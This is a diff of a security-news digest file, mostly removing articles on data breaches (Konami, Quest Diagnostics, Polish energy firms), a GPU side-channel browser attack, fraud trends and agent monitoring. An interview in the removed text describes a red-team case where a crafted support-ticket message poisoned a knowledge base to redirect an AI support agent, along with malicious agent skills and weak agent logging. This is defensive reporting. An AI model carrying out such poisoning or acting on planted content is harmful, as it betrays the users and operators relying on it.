-2026-12-21 · SecurityWeek
-Evidence: press · single source · full text
-
-> The data breach, the company says, occurred on December 16, when a threat actor gained unauthorized access to data associated with the Konami Style online store
-
-Japanese entertainment giant Konami has disclosed a data breach potentially impacting 2.24 million user account records.
-
-Konami builds and sells video games, including Castlevania, eFootball, and Metal Gear, runs arcade operations, and develops gaming machines and casino management systems for global markets. It also operates fitness clubs in Japan.
-
-The data breach, the company says, occurred on December 16, when a threat actor gained unauthorized access to data associated with the Konami Style online store.
-
-According to Konami’s incident notice, the hackers likely stole customer registration information from the service. The data ranges from July 24, 2003, to December 16, 2026.
-
-The compromised data includes names, addresses, phone numbers, email addresses, dates of birth, purchase histories (including product IDs, amounts, and dates), and login IDs. The attackers did not access account passwords, the company says.
-
-Additionally, the attackers might have stolen details associated with 6 million transactions. These records cover the same timeframe and contain shipping information such as names, addresses, and phone numbers.
-
-Advertisement. Scroll to continue reading.
-
-Konami notes that the transaction data may largely overlap with the leaked registration records. Other information the hackers might have stolen includes game digital codes, including those for already sold content.
-
-In a separate notice, Konami Sports revealed that the incident exposed data from an online shop it discontinued in 2023.
-
-The information includes roughly 390,000 customer records, such as names, addresses, phone numbers, email addresses, dates of birth, purchase histories, and gender details, and 2,800 expired payment card records, including card numbers, expiration dates, and security codes.
-
-Konami Sports says the exposed records were registered by April 15, 2018. The hackers did not access its sports club membership system.
-
-In response to the data breach, the entertainment giant blocked external access, suspended the online store, and carried out its response plan. The company launched an investigation and notified Japan’s Personal Information Protection Commission.
-
-Konami will notify the affected people as soon as its investigation into the scope of the incident has been completed. In the meantime, it recommends that users remain vigilant for suspicious phone calls, emails, and text messages impersonating the company.
 
 ### [Fake Christmas invitations used to install remote control software ScreenConnect](https://securityaffairs.com/206082/security/fake-christmas-invitations-used-to-install-remote-control-software-screenconnect.html)
 2026-12-21 · Security Affairs
@@ -3673,165 +5669,9 @@ The supply chain is only one part of the story. The full report also covers:
 
 Methodology: Check Point Software commissioned independent research agency Censuswide to survey 204 Chief Information Security Officers and Heads of Security in large and medium-sized businesses across the UK in October 2026.
 
-### [Your compromised AI agent may look like a productive one](https://www.helpnetsecurity.com/2026/12/21/ankita-gupta-akto-ai-agent-monitoring/)
-2026-12-21 · Help Net Security
-Evidence: press · single source · full text
-
-> In this interview, Ankita Gupta, CEO of Akto, talks about how security teams can spot and investigate attacks run by AI agents
-
-In this interview, Ankita Gupta, CEO of Akto, talks about how security teams can spot and investigate attacks run by AI agents. She explains which human habits disappear when an agent does the work, and why dwell time alone tells a board too little.
-
-Gupta covers what agent logs should record, why each agent needs its own identity, and how to match an agent’s log to the system it changed. She describes a case where one employee’s machine held about 400 agent skills, roughly half of them malicious.
-
-Human intruders leave behavioral tells: they work during business hours in their own time zone, they make typos, they stop to think. When an agent is driving, which of those tells disappear first, and do any of them survive?
-
-Human attackers have think-time baked into everything they do. They pause to read a response, second-guess themselves, get distracted, try something dumb and backtrack. An agent can move on as soon as it gets a result. What you can see is a session where the recon, the hypothesis and the exploit attempt all happen back-to-back with almost no gap between them.
-
-Think-time is the first tell to go, so the pauses between actions are what I’d put the least weight on. Working hours can still show up in when someone starts a session or steps in to approve an action. Inside a run, a pause could come from a slow tool or a retry. I’d put less weight on typos, too and pay more attention to repeated errors and what the session does after each one.
-
-The second thing is breadth. A person tends to go deep on one lead because their time is limited and expensive. An agent doesn’t have that problem. It can cheaply try dozens of versions of the same idea at once, hitting auth, MCPs, agents, APIs, tools and data all at the same time with basically the same logic. When I see that kind of parallel, repetitive probing across a bunch of different surfaces at once, I look at what changed after each response. Speed and parallel activity alone could also come from scripts.
-
-That’s the pattern I’d investigate: a burst of failed requests, followed by changes in what the session tries next. But the part that really gets my attention is when the activity crosses systems the security team usually investigates separately.
-
-We saw this play out during a red-teaming engagement against a customer’s AI-powered support tool. Instead of going after the API directly, the agent noticed the support tool could touch both a knowledge base and a ticketing system. So, it planted a crafted message inside a support ticket, which got pulled into the knowledge base. Then, in a totally different session later on, it referenced that planted content to change how the support agent behaved. The agent found it because it treated the two systems as one connected thing, not two separate products. If you only looked at the later session, you’d miss where the behavior started.
-
-When reconnaissance, exploitation and lateral movement shrink from weeks to minutes, what happens to the dwell-time figures companies report to their boards? Which metric would you stop trusting first?
-
-I’d stop relying on company-wide mean time to detect as a standalone board metric. Dwell time still tells me how long a confirmed compromise went undetected. What I want to know next is whether we detected and contained it before the attacker did what they came to do. If sensitive records were already accessed by the time we alerted, a short dwell time can still sit alongside a serious incident.
-
-For the board, I’d put three events on the same timeline: when we first detected the intrusion, when the first confirmed harmful action occurred, and when we contained it. If we saw probing earlier, I’d include that and say whether it generated an alert at the time or only became clear during the investigation. That tells the board whether we had a chance to intervene before the impact.
-
-The better question is how early you saw it. You don’t need to catch the attack that works. You just need to notice the looking. That pattern shows up whether or not the attack ever lands, which means if you’re paying attention to the right things, you catch the attack in recon before anything real gets touched, instead of finding out after the damage is done.
-
-Agents often work through legitimate tools, valid credentials, approved APIs and SaaS connectors. When every action looks authorized, where do you go for ground truth?
-
-A lot of security programs are focused on whether someone is allowed to access a system, but with agents, that’s only half the picture. An agent can take the wrong action even when nothing about its access was technically unauthorized, which is a different failure mode than the one most security programs were built to catch.
-
-Companies should establish a baseline for how their own agents normally behave, including which tools they use, what information they access and the sequences of actions they typically perform. Behavioral monitoring looks at how the agent operates, including unusual tool combinations, rapid movement between systems, repeated attempts and deviations from its expected purpose.
-
-Tracing the execution path is the next critical piece, meaning which tools the agent invoked, which MCP servers it reached and which records it changed. Without the trace, a productive agent and a compromised one look identical until the damage surfaces somewhere else. Start with the audit log of the system that owns the record. Use it to confirm what changed, then match that event to the agent run and the identity that made the call.
-
-Shared credentials are one of the biggest gaps I see, because investigators are left guessing whether a person or an agent took an action. A log line showing an employee accessed production storage could mean an agent she deployed 6 months ago did it with a credential she forgot about. Every agent needs its own identity, separate from any employee’s login and scoped to what the task requires.
-
-Where defenders still have an edge is context. A defender who’s done the work already has it for free. You know your own schema, your own traffic patterns, which agents you actually have running and what they’re supposed to be doing. The attacker is spending time and making noise to learn things you already know.
-
-What should every internal AI agent record about its own actions so investigators can trace what it did if it gets hijacked? Which fields do vendors usually leave out?
-
-When an agent takes a harmful action, responders need to reconstruct what it was asked to do, which tools and data it touched, which identity it used and whether it was manipulated or misconfigured. Few companies capture agent activity in enough detail to answer those questions. Every action, autonomous or approved, should trace back to the agent that took it, the human or system that delegated the authority, and the policy it ran under.
-
-The first field I’d check for is the request ID or audit-event ID from the system the agent called. An agent log might show that a tool was called to update a support ticket. The ticketing system’s audit log can show which ticket changed and which account changed it. The agent’s log should preserve the downstream ID alongside its run and tool-call IDs. A shared trace ID recorded by both systems can serve the same purpose. That’s how an investigator can match the two records.
-
-The second thing I’d check is where the decision was made and what happened next. For a sensitive action, record whose permissions were used, which policy applied, who approved it if approval was required, and whether the call was blocked before it was sent, rejected by the destination, or completed. If the policy blocks a call before it reaches the destination, the agent or gateway needs to record the attempt. There will be no destination event to find.
-
-Where is the hype running ahead of what you see in real cases? Which claims about autonomous attackers make you roll your eyes?
-
-The risks companies are dealing with today are much more ordinary than some of the scenarios that get the most attention. Agents are often given more access than they need, employees can install plugins that come bundled with software they already trust, and company data can end up in free chatbot accounts without anyone thinking through where that information is going. In one deployment, we found about 400 agent skills installed on a single employee’s machine, and roughly half of them were malicious. Our first question was where they were coming from. It turned out the employee hadn’t downloaded anything malicious on purpose. They had installed an AI app for work, and the skills came with it.
-
-Some permission incidents can start with no attacker at all. They can look like an agent that deleted what it was allowed to delete, shared what it was allowed to share, or kept running after its owner thought it had stopped.
-
-There is also a scale problem on the other side. Attackers are using many of the same AI tools that defenders have access to, which means one person can now automate work that previously would have taken a much larger team, making familiar attacks easier to run at scale.
-
-The claim I’d push back on is that because an agent ran several stages of an intrusion, it must also have picked the target and run the whole operation on its own. Public cases show that agents can take on a lot of the work. They also show people choosing targets and models reporting results that didn’t hold up. In the deployment above, the immediate problem was knowing what employees’ agents had loaded and what those components could reach. That’s where I’d start: pick an agent that can make changes in production and ask its owner to show what it can do, which actions require approval, and how the team would stop it mid-run.
-
-Sweet Security: Proactive runtime security for cloud and AI
-
 ### [N0n Ransomware targets Amazon, Accenture, Ford and Shopify, Raising concerns over large scale Data Theft](https://news.google.com/rss/articles/CBMi2AFBVV95cUxQU3l6Y1o2aGhMb2cwTUFYVmdXNDd1UVVXU0haUUpSQmd3bUxTbmRsTjNxaUUySVJaZGFEeXhJdllLc0lqbVZfaDZ1UVo4Qm16NU9wZk1QbUZfblgtbkM2ZHk2bGtNajY1bUhSNG4zLTdoMzhfdWVfRGpjb3hoSnh5ZjlnLU50ekpvVUlDUEY4NE1hWnpXLTFSai1nMUFyTlpVUWxNMG9HVjd6UzlHMVZrbEhtQ2hBaUpydU9UekpDVnNDT0Jkd2g5UWc3UUt2UVNhcXRhcmJuc28?oc=5)
 2026-12-21 · Google News: NCC Group · Accenture
 Evidence: aggregator · aggregator only · no text
-
-### [Your browser tabs can spy on each other through the GPU](https://www.helpnetsecurity.com/2026/12/21/research-gpu-side-channel-attack/)
-2026-12-21 · Help Net Security
-Evidence: press · single source · full text
-
-> Attackers have homework to do First, someone has to get the code in front of a victim
-
-Researchers have built a browser attack called GPUScope that lets one web page work out which site or video you have open in another tab. It runs on JavaScript, and it works in Chrome, Safari, and Firefox.
-
-The team, from Ruhr University Bochum and the Max Planck Institute for Security and Privacy, reported the problem to Google, Mozilla, and Apple. All three acknowledged the risk. They are putting other kinds of vulnerabilities first, though, and have decided against an immediate fix. That leaves people who open a booby-trapped page exposed for now.
-
-Your tabs share one graphics chip
-
-Browsers work hard to keep tabs apart. A page in one tab isn’t supposed to know what you’re doing in the next. But those tabs still send their drawing work to the same graphics chip, or GPU, where the jobs wait in line.
-
-GPUScope keeps dropping tiny jobs into that line and timing them. When another tab is busy, they take longer. Different sites and videos cause different patterns of delay, and a machine learning model can learn to tell them apart.
-
-Think of standing in line at a coffee shop. You can’t see what the person ahead of you ordered, but a long wait tells you it wasn’t a black coffee.
-
-This is called a side channel, meaning information that leaks through how a system behaves. A VPN won’t help, because the leak happens on the device.
-
-It’s good at guessing, until you open more tabs
-
-The researchers gave GPUScope a list of 100 popular websites and had it guess which one was open. It was right about nine times out of ten, after watching for only a few seconds.
-
-Videos were harder. It needed about half a minute to recognize a popular YouTube music video, and the results varied a lot from one computer to the next.
-
-Real browsing is messier than that, so the researchers tried again with a handful of extra tabs open. Accuracy dropped sharply, though GPUScope still did far better than random guessing.
-
-Attackers have homework to do
-
-First, someone has to get the code in front of a victim. A malicious ad would do it, and so would a compromised third-party script. The page can then sit in a background tab.
-
-The attacker also needs a computer set up like the victim’s to train the model, which can only name sites or videos it has already seen. Browsers help with the setup by telling web pages which GPU a computer has.
-
-All of that suits someone with a short list of things to look for, such as a censor checking who is watching a banned video.
-
-Using a second browser may not protect you either. In one test, GPUScope ran in Firefox and could usually tell which site was open in Chrome.
-
-Today’s defenses don’t stop it
-
-Browsers made their clocks less precise after Spectre, a processor flaw that attackers could exploit through careful timing. GPUScope still works with those blurrier clocks. Tor Browser’s clock is far coarser and blunted the attack in simulations, but a clock that coarse also breaks websites that need accurate timing.
-
-“Our probe is not designed to be stealthy,” the authors write. It sends jobs to the GPU far more often than ordinary web pages do, and no current browser checks for that.
-
-The team suggests capping how often a page can send work to the GPU, then asking the user’s permission for anything above the cap, much like a camera prompt. Where to set that cap is still an open question.
-
-Until browsers change, the practical step is to limit whose code gets to run. If you manage a website, review its ads and third-party scripts. If you’re just browsing, close tabs you don’t trust.
-
-The researchers are still working with the browser makers on remedies. They also plan to publish the attack code.
-
-### [Why fake a customer when you can hijack a real one?](https://www.helpnetsecurity.com/2026/12/21/customer-account-takeover-fraud/)
-2026-12-21 · Help Net Security
-Evidence: press · single source · full text
-
-> Nearly nine in 10 said AI has made their fraud detection more accurate
-
-Fraudsters are breaking into real customers’ accounts, or talking the owners into sending the money themselves. Those two schemes are now the ones U.S. financial institutions most often name when asked what fraud they see. Last year’s leader, synthetic identity fraud, where a criminal signs up as a made-up person, has dropped to fifth.
-
-Survey findings (Source: Alloy)
-
-The Harris Poll surveyed 508 fraud decision-makers at banks, credit unions, and fintechs from August to October.
-
-The customer is real, and so is the login
-
-Account takeover is what it sounds like: someone gets into your account and uses it. Nearly half of respondents put it among their three most frequent types of fraud.
-
-Authorized push payment fraud, or APP fraud, came in close behind. Here the scammer doesn’t need to break into anything. A convincing story gets the owner to send the money.
-
-That leaves the bank in an awkward spot. “The customer passes every identity check because it really is them,” said Parilee Wang, Alloy’s chief operating officer and chief product officer.
-
-A takeover can look just as clean, since the criminal often has working credentials. The clues, Wang said, are in what changes: an unfamiliar device, a new phone number, a payment to someone the customer doesn’t usually pay. Each is easy to explain away. Seen together, they’re worth a closer look.
-
-Most catch it when the money moves
-
-Six in 10 respondents said they usually spot fraud during a payment or after it. Most of that group flags it in real time, so there may still be a chance to step in. But fewer than a third usually catch it at login, where a warning would buy them more time.
-
-So what’s in the way? About a third blamed customer data scattered across separate systems, and about as many blamed old technology that can’t support newer login checks.
-
-That’s how a warning gets stuck in one department. Sara Seguin, Alloy’s principal advisor of fraud and identity risk, wants a suspicious login in the mobile app to change how the call center vets that customer’s next call.
-
-AI is helping both sides
-
-There is some good news. While 58% of institutions said fraud attempts rose this year, that’s down from 67% last year. Fraud is still climbing at most of them, but the group has shrunk.
-
-Nearly nine in 10 said AI has made their fraud detection more accurate. More than three-quarters also said they’re having trouble keeping up with AI-generated fraud.
-
-About half say they already use agentic AI, meaning software that can carry out tasks on its own, to fight fraud. Alloy CEO Tommy Nicholas sees a gap up close. Among the company’s 900-plus customers, he said, almost none have agents handling live fraud investigations.
-
-Investigations are one slice of fraud work, so the two claims can coexist. Still, if a vendor tells you your competitors are already running AI agents, ask what those agents do all day.
-
-About a quarter of institutions want AI making fraud decisions with no human review within the next year, up from 17% today. Wang expects criminals to hand agents more work too, and to run more takeovers and scams than human crews could manage.
-
-Sweet Security: Proactive runtime security for cloud and AI
 
 ### [As financial sector maps out 2027 risks, AI hacking dominates concerns](https://news.google.com/rss/articles/CBMixwFBVV95cUxQam1zNHFTUXF5dW5jcWwwRnlxYlBYY1BicmlEX0sxR0s0VTB1WGhHX2J4YUpPZ3A2a3RUTHN6SUpfOXZndUlWNE42MHIxalR1QnUza01FU0VKWkw5QjBmZFlsZFF2OS1NRm1LVGpacVlYdGZBdDlTQnY3OVhiX2hnQ3lHVHZCLUtBOThERnVhZFJHa1B6dmtEQzBuYnFscHdFODZEcDhDZUcyd2J3aGszemkteHlQU2tYdTN5ZFZiN01vWUNFajVj0gHHAUFVX3lxTFBqbXM0cVNRcXl1bmNxbDBGeXFiUFhjUGJyaURfSzFHSzRVMHVYaEdfYnhhSk9ncDZrdFRMc3pJSl85dmd1SVY0TjYwcjFqVHVCdTNrTUVTRUpaTDlCMGZkWWxkUXY5LU1GbUtUalpxWVh0ZkF0OVNCdjc5WGJfaGdDeUdUdkItS0E5OERGdWFkUkdrUHp2a0RDMG5icWxwd0U4NkRwOENlRzJ3YndoazN6aS14eVBTa1h1M3lkVmI3TW9ZQ0VqNWM?oc=5)
 2026-12-20 · Google News: PwC · PwC
@@ -4100,78 +5940,6 @@ Critical Linux kernel flaw allows remote root attacks on MPTCP servers
 GitHub says hackers breached 4,300 internal repos in May incident
 
 Learn to automate real work with this Claude course for $14.97
-
-### [Konami breach impacts up to 2.24 million accounts dating back to 2003](https://www.bleepingcomputer.com/news/security/konami-breach-impacts-up-to-224-million-accounts-dating-back-to-2003/)
-2026-12-19 · Bleeping Computer
-Evidence: press · 2 sources · full text
-
-> Konami highlighted its immediate response after detecting the unauthorized access, blocking the attackers from its network, suspending the affected service, and initiating...
-
-Japanese gaming giant Konami disclosed that hackers accessed systems storing account data dating back to 200onat its online store, Konami Style.
-
-The company says that the incident impacts up to 2.24 million customer registration records and up to 6 million shipping transaction records.
-
-The hacker may have also obtained already sold digital game codes used for some Konami games and downloadable content.
-
-Konami is a major Japanese video game developer, publisher, and entertainment conglomerate, with an annual revenue of over $3 billion.
-
-They are known for video game titles such as Metal Gear Solid, eFootball (Pro Evolution Soccer), Silent Hill, Castlevania, and Bomberman, as well as the Yu-Gi-Oh! trading card game.
-
-Konami Style is the game company's official storefront in Japan, shipping to domestic addresses.
-
-According to Konami's announcement, customer data between July 24, 2003 and December 16, 2026, may have been leaked:
-
-Name
-
-Date of birth
-
-Telephone number
-
-Address
-
-Email address
-
-Purchase history (product ID, amount, date)
-
-Login ID (passwords not included)
-
-The exposed shipping information records, totaling 6 million, include only names, telephone numbers, and addresses.
-
-Passwords were not included in the potentially exposed registration data, and the company confirmed that no credit card information was leaked.
-
-Konami highlighted its immediate response after detecting the unauthorized access, blocking the attackers from its network, suspending the affected service, and initiating emergency maintenance.
-
-The gaming company also launched an investigation into the incident and has reported the event to Japan's Personal Information Protection Commission.
-
-Konami plans to inform affected customers individually by email. The current recommended action is to be cautious about unsolicited communications that may impersonate the firm or its services.
-
-“Please exercise caution and refrain from accessing any URLs provided, replying, or disclosing personal information,” Konami advised.
-
-The company did not disclose any details about the attacker, and no ransomware group has claimed the attack as of writing.
-
-Konami's disclosure follows two other major data breaches affecting Japanese gaming companies in recent months. In October, Capcom disclosed a breach of its CAPCOM ID service that exposed data associated with 11.7 million accounts.
-
-In November, SEGA confirmed that a breach at its third-party newsletter provider exposed the email addresses of 2.2 million subscribers.
-
-3,000 AI builds later, ask us anything
-
-On December 15th, join Eoin Hinchy, our co-founder and CEO; Martin Moroney, our Head of AI Transformation; and Christina Troy, our Sr. Manager, IT for an open conversation about what worked, what didn't, and what we learned along the way.
-
-Bring your questions and get candid insights!
-
-Register and ask your question
-
-Related Articles:
-
-SEGA newsletter data breach exposes 2.2 million email addresses
-
-Capcom confirms data breach affecting 11.7 million accounts
-
-Luxury watchmaker OMEGA discloses data breach impacting customers
-
-Hostelworld data breach exposes guest bookings, contact details
-
-Nestlé confirms cyberattack impacting customer, partner data
 
 ### [Never-before-seen cyberweapon used in US water system attacks](https://databreaches.net/2026/12/19/never-before-seen-cyberweapon-used-in-us-water-system-attacks/)
 2026-12-19 · Databreaches.net
@@ -4803,127 +6571,9 @@ Mutex algorithm
 
 def modified_fnv1a_64(data: bytes) -> int: h = 0xCBF29CE484222325 prime = 0x100000001B3 for b in data: h = b ^ ((prime * h) & 0xFFFFFFFFFFFFFFFF) return h data = b"suomi_com_guard_" + "DESKTOP-QV4TDIE".encode('utf-16-le') print(f"{modified_fnv1a_64(data):016x}") eca492c96f13c401
 
-### [Quest Diagnostics breach exposes health data of 2.45 million patients](https://www.bleepingcomputer.com/news/security/quest-diagnostics-breach-exposes-health-data-of-245-million-patients/)
-2026-12-18 · Bleeping Computer
-Evidence: press · 4 sources · full text
-
-> The company discovered on October 21, 2026, that a threat actor had gained unauthorized access to its Quanum Lab Services Manager (LSM) system
-
-Clinical laboratory giant Quest Diagnostics has confirmed that a data breach disclosed in October has exposed the personal and medical information of approximately 2.45 million individuals.
-
-Quest Diagnostics is one of the largest clinical laboratory companies in the United States, serving one in three U.S. adults annually and generating more than $11 billion in annual revenue.
-
-The company discovered on October 21, 2026, that a threat actor had gained unauthorized access to its Quanum Lab Services Manager (LSM) system.
-
-Quanum LSM is an online platform healthcare providers use to order laboratory tests, access patient test results, and manage laboratory services.
-
-At the time, the company believed that patient records had been exposed in the breach but had not yet determined what types of information were compromised or how many individuals were affected.
-
-In a new Form 8-K filing with the U.S. Securities and Exchange Commission (SEC), Quest Diagnostics confirmed that the hacker accessed sensitive patient information for 2.5 million people.
-
-"The Company is notifying approximately 2.45 million individuals affected by this incident via direct mailed notices as required by law," reads the SEC filing.
-
-The exposed information varies by individual and may include:
-
-Names, contact information, gender, and dates of birth.
-
-Social Security numbers.
-
-Laboratory tests ordered, diagnosis codes, and test results.
-
-Health insurance plan names and group or member identification numbers.
-
-Quest Diagnostics is also notifying regulators and has arranged for Kroll to provide complimentary identity monitoring services to affected individuals.
-
-The company says the incident has not materially disrupted its business operations and does not currently expect the breach to have a material impact.
-
-3,000 AI builds later, ask us anything
-
-On December 15th, join Eoin Hinchy, our co-founder and CEO; Martin Moroney, our Head of AI Transformation; and Christina Troy, our Sr. Manager, IT for an open conversation about what worked, what didn't, and what we learned along the way.
-
-Bring your questions and get candid insights!
-
-Register and ask your question
-
-Related Articles:
-
-Quest Diagnostics confirms data breach exposed patient records
-
-EVE Online data breach exposes players' real-world identities
-
-Monash IVF data breach exposes fertility, patient data
-
-DoorDash discloses data breach caused by AI-powered cyberattack
-
-Port of Rotterdam Authority discloses data breach after cyberattack
-
-### [Deloitte reveals hackers stole payroll data of nearly 390,000 employees](https://news.google.com/rss/articles/CBMivwFBVV95cUxNYmlkXzVvRkF1TEpaQjFyYzY4U3ZXUXY4bjNFT1Z2OUE4SlBpU3V2cmFGMlVZRFQ4UUVVWE9UOVdzM3lDNEdkXzBlRkdnMTBHMzh6OGZEc3lPRldyV2Q5OEcyTVV1Nm1iYlY1R3VhM0llaXhUV3paYW1HTHBjYzdxUjB0NEZxUERSUW4tREFtYWlnenUxY1pyQ1I0WmRCSVdaVXVwUzVySHh2Sk03V0lOTzkyS0M2dkp6Z1RDa0ZWMA?oc=5)
-2026-12-18 · Google News: Deloitte · Deloitte
-Evidence: aggregator · aggregator only · no text
-
 ### [Hackers Hit 2 Polish Energy Companies, Cause Disruption](https://www.darkreading.com/cyberattacks-data-breaches/hackers-hit-2-polish-energy-companies-disruption)
 2026-12-18 · Dark Reading
 Evidence: press · single source · no text
-
-### [Polish energy giants hit by cyberattacks disrupting gas station sales](https://www.bleepingcomputer.com/news/security/polish-energy-giants-hit-by-cyberattacks-disrupting-gas-station-sales/)
-2026-12-18 · Bleeping Computer
-Evidence: press · single source · full text
-
-> Yesterday, the company announced that its infrastructure had been targeted by “a serious cyberattack,” and while its refineries and energy facilities continued to operate, card...
-
-Two major Polish energy firms, Orlen and Tauron, have been hit by cyberattacks that disrupted operations and may have compromised data.
-
-According to a government spokesperson, both incidents are serious and have triggered state-backed crisis management responses. At this time, there is no evidence of a connection between the two attacks.
-
-Orlen is Central and Eastern Europe's largest integrated energy group, operating across oil and gas extraction, refining, petrochemicals, electricity generation, and fuel retail.
-
-It operates seven refineries and 3,500 fuel stations across seven countries, and has an annual revenue of $71.2 billion.
-
-Yesterday, the company announced that its infrastructure had been targeted by “a serious cyberattack,” and while its refineries and energy facilities continued to operate, card payments at Orlen fuel stations suffered disruptions.
-
-Roughly eight hours later, the company announced that it resumed fuel distribution at its depots, while the restoration of all electronic systems is expected to be gradual.
-
-Limited impact on Orlen fuel stations and wholesale fuel orders processing and distribution has also been reported in the Czech Republic and Lithuania.
-
-Polish Energy Minister Miłosz Motyka stated that Orlen had pointed to Russia as the likely perpetrator, but no definitive attribution has been made.
-
-Polish media also reported that employees at the firm were told not to turn on their computers and to wait for further instructions.
-
-Tauron also targeted
-
-Tauron disclosed a similar incident where attackers gained unauthorized access to IT systems used by its sales subsidiaries, TAURON Sprzedaż and TAURON Sprzedaż GZE.
-
-The company took its customer service operations offline to contain the threat and secure customer data.
-
-Tauron Polska Energia is one of Poland’s largest electricity utilities, with an annual revenue of $9.1 billion.
-
-It specializes in power generation, distribution, retail electricity sales, and district heating, with its electricity distribution network covering 18.5% of Poland's territory, serving over six million customers.
-
-Preliminary findings indicate that the attackers may have obtained personal information belonging to a “significant number of customers.”
-
-As a precaution, the company advises customers to lock their PESEL national identification numbers, remain vigilant against phishing attempts, and avoid sharing credentials, authorization codes, or banking information.
-
-The company will notify affected customers directly if the investigation establishes that they were impacted.
-
-3,000 AI builds later, ask us anything
-
-On December 15th, join Eoin Hinchy, our co-founder and CEO; Martin Moroney, our Head of AI Transformation; and Christina Troy, our Sr. Manager, IT for an open conversation about what worked, what didn't, and what we learned along the way.
-
-Bring your questions and get candid insights!
-
-Register and ask your question
-
-Related Articles:
-
-Czech government shuts down IT systems to contain cyberattack
-
-UK probes suspected AI-powered cyberattack on pensions department
-
-South Korea’s power giant KEPCO confirms data breach impacting 1.5 million
-
-France blames Iranian hackers for supermarket attacks that sparked fires
-
-FBI, CISA warn of cyberattacks targeting refrigeration systems
 
 ### [Hostelworld admits breach after guests are hit by WhatsApp booking scam](https://www.bitdefender.com/en-us/blog/hotforsecurity/hostelworld-breach-whatsapp-booking-scam)
 2026-12-18 · Graham Cluley
@@ -6257,10 +7907,6 @@ Dialing for Data: Inside The Com’s High-Profile Heists – Unit 42, Palo Alto 
 
 Out of the Crypt: The Evolving Cyber Extortion Economy – Unit 42, Palo Alto Networks
 
-### [In Other News: Deloitte Breach Affects 390k, Google’s Gemini Titanium, Record Crypto Theft](https://news.google.com/rss/articles/CBMitwFBVV95cUxQTWxuYWRUR1dvRGh5cEpWSHctNlhiODdHak5tdG5XLVBDZFBEa2Q1VWtyNGI3QVR1T05oUmstN0ZUM1puXzEzazNmWS1QYW5ldXduTkY2NGc0c0ppMDJOM0ZzaERXMm0yTFlsR2haMHRfNFREeTBLbFRQTzVzWnZZMHp6T28zdXNXS3JfTGVzcnFXWUpyd05BbV84eDJsS1p3TktUdEN3QTdua0lWV1NTQ1hFNGpQWnPSAbwBQVVfeXFMTjBBa2s0cFlwTXRWTmVSUG8tOXRTWkV1dDJMRmY4Y1hZOHdqejl4X1FaQXFCZlBjZU1FVllRTlJ2aHJPRHdRTE1VVWJITTRLRGE3MDBrUFFkNlJzVEI0YS1EWnFrWHZOalBsV3RxNFEzZ2I4enpGc3BmcDQ3VWp0cTFPWGllMktSb1gtUzZmR0pTVDRjWXhWSG91dndJUksxa2x0OHZpcU9XTGNvc1pBVW41WHBKXzlUbDJpWmw?oc=5)
-2026-12-18 · Google News: Deloitte · Deloitte
-Evidence: aggregator · aggregator only · no text
-
 ### [1Password to ditch corporate Linux devices after bogus job interview led to breach](https://www.theregister.com/security/2026/12/18/1password-to-ditch-corporate-linux-devices-after-bogus-job-interview-led-to-breach/5317662)
 2026-12-18 · The Register Security · 1Password
 Evidence: press · single source · full text
@@ -6794,14 +8440,6 @@ Four questions to ask any potential AI validation vendor
 Download the white paper and replace "Uhhh, we turned the guardrail on" with proof.
 
 Note: This article was written and contributed by Sila Ozeren Hacioglu, Security Research Engineer at Picus Security.
-
-### [Deloitte data breach exposed info of nearly 390,000 employees](https://news.google.com/rss/articles/CBMisgFBVV95cUxQX2JnWFdnZ2c4TVRzOHZtbzVHZHpHYk9zM2pDUU5CS3FhUzZVbUZSMWZ6eGhzNG1sWE1DZ2xzUmMtZmU3bUN3WmtKUXVYMzdMZUdiNXp4ZVozX05LeUxSb3JvYkU1cHcxdXp0QVdKVDJlZkpVNW92SXh2eEpROW9KVWVGUmhPazJqVVB0TmdkODhoYjVxWVFPZ0xCc3RDUHpoRDNtMVRHSFA5M1BkRUNqbmZn0gG3AUFVX3lxTE1lRlhadGpyUElocHRheTVrUzhoTjhRMm1MNExRV0R3RVZ3eFV3TnJxLUhBTXI1UG8xRW41TGN2N24ycEprUGd0QXgzMlVGdG5XUUN3NEk3WDdaUXdBYU1tZmc5UWVNUTJKbXFzVGdweTVoUGxZN3YwS1QzZnNKT2tLdXJnVmJNS1kxd2RSMm85aEJoZjN1VmVOV0JRZjYxVlByWllDLWlWdWRHVlpWLWxyR2IySjgwVQ?oc=5)
-2026-12-18 · Google News: Deloitte · Deloitte
-Evidence: aggregator · 2 sources · no text
-
-### [2027: WWT targets over one million voters in Kogi east for Tinubu’s re-election](https://news.google.com/rss/articles/CBMitAFBVV95cUxNalRRUnZOM1FWWkM4Sl9Td1RpOUs0eWphWEpDeWU0QnRVQlhCUG9oMThjb1JjQklndkotWEF0VnBvRVpDTmNpSS01THM0TmdEUkY3ZDF1bVJ5clJBSEk3LWVTV1BKSDBkRVgzTHBiSGJubHVxRnVfWXdIcGRoNU9oLVFkel85ZWRiVDdvMEtVTlNrTlBORjN1OGo1bHZBQ1hZNnZSLVNaQ2RldGlzeXFCTjhHb1XSAboBQVVfeXFMTi1NZ1d1Z3RZMEZlMHJHc2JpWncwRXh0VVNsOFNJenhUTkNwczlQRDVDcThMb3NYVGhabDhHQXBYTy03eXhiU2VvcmZ0TGhOSFRKRGJ4Ny1mdHVacWV1SmpWUl9vV1V5bzVURW9TaVZUX0toY1h0VkloYVRPQzJtQU9TY3FIOGVDQTJsTjFkODd0dXFJVUx1OWVCY0xMSHhwZS1aMVhWT1Z2Q0RPV0UxUUVWaUhaR2E5UkpR?oc=5)
-2026-12-18 · Google News: WWT · WWT
-Evidence: aggregator · aggregator only · no text
 
 ### [Blue Badge holders' personal details exposed in parking supplier breach](https://www.theregister.com/security/2026/12/18/blue-badge-holders-personal-details-exposed-in-parking-supplier-breach/5317266)
 2026-12-18 · The Register Security
@@ -7341,6 +8979,10 @@ ebb9f634ae7fec9b4627b7d33479ea802454e661
 
 6f01cd49c559ff36f86ddb79d1833f591f81c9ea
 
